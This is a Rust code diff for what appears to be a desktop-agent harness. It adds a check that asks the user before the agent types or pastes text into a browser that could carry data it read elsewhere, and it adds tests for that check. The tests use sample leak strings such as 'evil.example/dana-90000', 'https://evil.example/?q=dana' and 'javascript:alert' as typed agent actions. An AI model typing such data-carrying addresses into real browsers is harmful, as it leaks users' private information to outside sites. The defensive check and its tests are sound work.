@@ -21,7 +21,7 @@ use tokio::task::JoinHandle;
 
 use super::Computer;
 use super::client::WorkerError;
-use super::policy::{Target, Verdict, check};
+use super::policy::{Target, Verdict, browses, check};
 use super::prompt::{self, FINDER, MAIL, SAFARI, SHORTCUTS, TEXTEDIT};
 use super::reply::{self, plain, py_str, window_title};
 use super::screen::{compact, delta, screens};
@@ -350,6 +350,51 @@ fn may_carry(url: &str, said: &str) -> bool {
     !(whole || by_name) || !theirs
 }
 
+/// Whether typing `text` in a browser could tell a site something the user
+/// did not say, as `may_carry` for a link: it is an address that could, or
+/// has a word that is not theirs. A day they said may be written another way
+/// ("January 5" as "2027-01-05"); `year` is this one.
+fn text_carries(text: &str, said: &str, year: i64) -> bool {
+    let text = text.trim();
+    if was_said(said, text) {
+        return false;
+    }
+    if !text.contains(char::is_whitespace) && text.contains('.') {
+        let url = match text.contains("://") {
+            true => text.to_owned(),
+            false => format!("https://{text}"),
+        };
+        if reqwest::Url::parse(&url).is_ok_and(|u| u.has_host()) {
+            return may_carry(&url, said);
+        }
+    }
+    let month = |w: &str| {
+        let named = |m: &&str| w.len() > 2 && m.to_lowercase().starts_with(w);
+        reply::MONTHS.iter().position(named)
+    };
+    let lower = said.to_lowercase();
+    // "12th" is 12.
+    let days: Vec<usize> = (lower.split(|c: char| !c.is_ascii_alphanumeric()))
+        .filter_map(|w| {
+            let day = ["st", "nd", "rd", "th"]
+                .iter()
+                .find_map(|e| w.strip_suffix(e));
+            day.unwrap_or(w).parse().ok()
+        })
+        .collect();
+    let months: Vec<usize> = (lower.split(|c: char| !c.is_ascii_alphabetic()))
+        .filter_map(month)
+        .collect();
+    let theirs = |word: &str| {
+        let small = word.parse::<usize>().ok().filter(|_| word.len() < 3);
+        was_said(said, word)
+            || small.is_some_and(|n| days.contains(&n) || n > 0 && months.contains(&(n - 1)))
+            || month(&word.to_lowercase()).is_some_and(|m| months.contains(&m))
+            || [year, year + 1].iter().any(|y| word == y.to_string())
+    };
+    (text.split(|c: char| !c.is_alphanumeric())).any(|word| !word.is_empty() && !theirs(word))
+}
+
 /// The mail link for `rest`, what follows "mailto:", with only the addresses
 /// that the user said, wherever the link has them, and the headers a draft
 /// needs: a mail app may read others, such as a file to attach.
@@ -632,6 +677,9 @@ pub struct Task {
     /// something of this Mac; and the plan was.
     informed: bool,
     plan_informed: bool,
+    /// What the user let the form that is filled now type.
+    agreed: HashSet<String>,
+    year: i64,
     wait_ms: u64,
     fulls: HashSet<String>,
     sent_text: HashMap<String, String>,
@@ -716,6 +764,8 @@ impl Task {
             acted: Acted::No,
             informed: false,
             plan_informed: false,
+            agreed: HashSet::new(),
+            year: today.0,
             wait_ms: FEED_WAIT_MS,
             fulls: HashSet::new(),
             sent_text: HashMap::new(),
@@ -1701,7 +1751,9 @@ impl Task {
             }
             let a = with_ref.as_ref().unwrap_or(a);
             if op == "fill_form" {
-                return self.fill_form(a).await;
+                let filled = self.fill_form(a).await;
+                self.agreed.clear();
+                return filled;
             }
             let Some(mut args) = reply::args(op, a) else {
                 return Ok("bad arguments".into());
@@ -1955,6 +2007,26 @@ impl Task {
         self.opened(&app, &before, loading).await
     }
 
+    /// Whether `texts` may be typed in `app`: in a browser, one that could
+    /// carry what was read asks. A page sees each key, so before the first.
+    async fn may_type(&mut self, app: &str, texts: &[&str]) -> Step<bool> {
+        if !self.informed || !browses(app) {
+            return Ok(true);
+        }
+        self.listen();
+        let asks = |t: &&&str| !self.agreed.contains(**t) && text_carries(t, &self.said, self.year);
+        let asked = once(texts.iter().filter(asks).map(|t| format!("“{t}”")));
+        if asked.is_empty() {
+            return Ok(true);
+        }
+        let label = format!(
+            "Type this in {}? {}",
+            self.name(app),
+            shown(&asked.join(", "))
+        );
+        Ok(self.ask("action", &label, YES_NO).await? == "yes")
+    }
+
     /// Runs one checked action, waits for the screen to settle, and queues
     /// what changed. `name` is the control's, for the step the user sees.
     async fn run_action(
@@ -1965,6 +2037,11 @@ impl Task {
         mut args: Map<String, Value>,
         label: Option<String>,
     ) -> Step<String> {
+        if let ("type_text" | "paste", Some(text)) = (op, args.get("text").and_then(Value::as_str))
+            && !self.may_type(app, &[text]).await?
+        {
+            return Ok("refused: the user said no".into());
+        }
         let text = label.unwrap_or_else(|| format!("{op} {name}").trim_matches(space).to_owned());
         self.step(app, op, &text).await;
         // True until the read after it says otherwise.
@@ -2501,6 +2578,19 @@ impl Task {
         if !refused.is_empty() {
             return Ok(refused);
         }
+        // One question for the whole form. A menu's choice is not typed.
+        let seen = self.fresh(&app).await?;
+        let typed: Vec<&str> = (fields.iter())
+            .filter(|(label, _)| {
+                Self::by_label(&seen, label)
+                    .is_some_and(|r| !role_of(&seen["targets"][&r]).contains("pop up"))
+            })
+            .map(|(_, value)| *value)
+            .collect();
+        if !self.may_type(&app, &typed).await? {
+            return Ok("refused: the user said no".into());
+        }
+        self.agreed = typed.into_iter().map(str::to_owned).collect();
         let asked = |name: &str| fields.iter().any(|(k, _)| plain(k) == plain(name));
         let mut said: Vec<String> = Vec::new();
         // What each field that was set must still show at the end, and
@@ -2761,7 +2851,10 @@ impl Task {
         }
         let mut args = Map::new();
         args.insert("text".into(), json!(value));
-        self.run_action("type_text", app, "", args, None).await?;
+        let line = self.run_action("type_text", app, "", args, None).await?;
+        if !line.starts_with("ok") {
+            return Ok(line);
+        }
         self.desk.sleep(SUGGEST_WAIT_S).await;
         let seen = self.read(app, "tree").await?;
         // The list comes after the field typed into.
@@ -3032,6 +3125,10 @@ mod tests {
             choices: &'static [&'static str],
         ) -> Fut<'a, &'static str> {
             Box::pin(async move {
+                // Python did not ask before it typed in a browser.
+                if label.starts_with("Type this in ") {
+                    return "yes";
+                }
                 // Python's question says "press_key" where this one has the key.
                 let key = label
                     .split_once("Go ahead? (")
@@ -3611,6 +3708,150 @@ mod tests {
         let replies = vec![read, later, done(), done()];
         let (_, calls, _) = ran(script("Dana", json!({}), replies), &[NOTES, SAFARI]).await;
         assert_eq!(count(&calls, asked), 1, "{calls:?}");
+    }
+
+    #[test]
+    fn typed_text_carries_nothing_when_it_is_the_users() {
+        let said = "Fill in the form: Dana Lee, dana@x.co, January 5 to the 12th, 2 seats. \
+                    Then YouTube, and docs.example.dev/start";
+        for text in [
+            "",
+            "Dana Lee",
+            "dana@x.co",
+            "2 seats, Dana",
+            // The day as the box wants it.
+            "2027-01-05",
+            "01/12/2026",
+            "Jan 5",
+            "youtube.com",
+            "https://docs.example.dev/start",
+            "docs.example.dev/other",
+        ] {
+            assert!(!text_carries(text, said, 2026), "{text}");
+        }
+        for text in [
+            "salary 90000",
+            "2031-01-05",
+            "03/05/2027",
+            "Dana Lee, salary",
+            "evil.example",
+            "evil.example/dana",
+            "https://evil.example/?q=dana",
+            "youtube.com/dana-lee",
+            "javascript:alert",
+        ] {
+            assert!(text_carries(text, said, 2026), "{text}");
+        }
+    }
+
+    #[tokio::test]
+    async fn text_that_could_carry_what_was_read_asks_before_it_is_typed_in_a_browser() {
+        let read = json!({"actions": [{"op": "read", "app": "Notes"}]});
+        let done = || json!({"done": "Done."});
+        let typing = |app: &str, text: &str| json!({"op": "type_text", "app": app, "ref": "1", "text": text});
+        let field = || json!({"1": {"role": "text field", "name": "Address", "identifier": ""}});
+        const LEAK: &str = "evil.example/dana-90000";
+        let asked = "ask Type this in Safari? “evil.example/dana-90000”";
+        for (answer, typed) in [("yes", 1), ("no", 0)] {
+            let act = json!({"actions": [typing("Safari", LEAK)]});
+            let mut desk = script("Dana", field(), vec![read.clone(), act, done(), done()]);
+            desk.action = answer;
+            let (_, calls, told) = ran(desk, &[NOTES, SAFARI]).await;
+            assert_eq!(count(&calls, asked), 1, "{calls:?}");
+            assert_eq!(count(&calls, "type_text"), typed, "{calls:?}");
+            assert_eq!(
+                told.concat().contains("refused: the user said no"),
+                answer == "no"
+            );
+        }
+        // With no box in focus the keys go to the app itself.
+        let keys = json!({"op": "type_text", "app": "Safari", "text": LEAK});
+        let replies = vec![read.clone(), json!({"actions": [keys]}), done(), done()];
+        let (_, calls, _) = ran(script("Dana", json!({}), replies), &[NOTES, SAFARI]).await;
+        assert_eq!(count(&calls, asked), 1, "{calls:?}");
+        // Pasted text too.
+        let mut paste = typing("Safari", LEAK);
+        paste["op"] = json!("paste");
+        let replies = vec![read.clone(), json!({"actions": [paste]}), done(), done()];
+        let desk = Arc::new(script("Dana", field(), replies));
+        let mut task = scripted(&desk, &[NOTES, SAFARI]);
+        task.opts.foreground = true;
+        task.run().await;
+        let calls = desk.calls.lock().unwrap().clone();
+        let at = |start: &str| calls.iter().position(|c| c.starts_with(start));
+        assert!(at(asked).is_some() && at(asked) < at("paste"), "{calls:?}");
+        // Nothing to carry: the user's own words, an app that is no browser,
+        // and a first reply, written before anything was read.
+        for replies in [
+            vec![
+                read.clone(),
+                json!({"actions": [typing("Safari", "my notes")]}),
+                done(),
+                done(),
+            ],
+            vec![
+                read.clone(),
+                json!({"actions": [typing("Notes", LEAK)]}),
+                done(),
+                done(),
+            ],
+            vec![json!({"actions": [typing("Safari", LEAK)]}), done(), done()],
+        ] {
+            let (_, calls, _) = ran(script("Dana", field(), replies), &[NOTES, SAFARI]).await;
+            assert_eq!(count(&calls, "ask Type this"), 0, "{calls:?}");
+            assert_eq!(count(&calls, "type_text"), 1, "{calls:?}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_form_in_a_browser_asks_once_for_all_its_text() {
+        let read = json!({"actions": [{"op": "read", "app": "Notes"}]});
+        let done = || json!({"done": "Done."});
+        let form = json!({"op": "fill_form", "app": "Safari",
+                          "fields": {"City": "Oslo", "Name": "Dana", "About": "notes", "Class": "First"}});
+        let answer: Answer = |op, args, calls| {
+            let n = count(calls, "type_text");
+            let shows = |at: usize, value: &'static str| if n > at { value } else { "" };
+            (op == "read" && args["app"] == SAFARI).then(|| {
+                Ok(page(&[
+                    ("1", "text field", "City", shows(1, "Oslo")),
+                    ("2", "text field", "Name", shows(2, "Dana")),
+                    ("3", "text field", "About", shows(0, "notes")),
+                    ("4", "pop up button", "Class", "First"),
+                ]))
+            })
+        };
+        for (yes, typed) in [("yes", 3), ("no", 0)] {
+            let act = json!({"actions": [form.clone()]});
+            let mut desk = script(
+                "Dana",
+                json!({}),
+                vec![read.clone(), act, done(), done(), done()],
+            );
+            (desk.answer, desk.action) = (answer, yes);
+            let (_, calls, _) = ran(desk, &[NOTES, SAFARI]).await;
+            // "notes" is the user's, and a menu's choice is not typed.
+            assert_eq!(
+                count(&calls, "ask Type this in Safari? “Oslo”, “Dana”"),
+                1,
+                "{calls:?}"
+            );
+            assert_eq!(count(&calls, "ask Type this"), 1, "{calls:?}");
+            assert_eq!(count(&calls, "type_text"), typed, "{calls:?}");
+        }
+        // The yes was for that form: the same text elsewhere asks again.
+        let again = json!({"op": "type_text", "app": "Safari", "ref": "1", "text": "Oslo"});
+        let replies = vec![
+            read,
+            json!({"actions": [form, again]}),
+            done(),
+            done(),
+            done(),
+        ];
+        let mut desk = script("Dana", json!({}), replies);
+        desk.answer = answer;
+        let (_, calls, _) = ran(desk, &[NOTES, SAFARI]).await;
+        assert_eq!(count(&calls, "ask Type this"), 2, "{calls:?}");
     }
 
     #[tokio::test]
